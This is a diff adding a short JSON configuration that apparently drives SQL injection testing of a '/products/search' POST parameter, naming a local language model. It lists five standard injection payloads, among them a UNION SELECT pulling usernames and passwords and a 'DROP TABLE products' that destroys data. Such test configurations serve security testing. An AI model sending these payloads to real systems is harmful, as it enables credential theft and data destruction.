@@ -1,0 +1,13 @@
+{
+  "endpoint": "/products/search",
+  "method": "POST",
+  "parameter": "term",
+  "model": "qwen3.5:4b",
+  "payloads": [
+    "' OR '1'='1",
+    "' AND '1'='1",
+    "' UNION SELECT username,password FROM users--",
+    "'; DROP TABLE products;--",
+    "' OR 1=1"
+  ]
+}
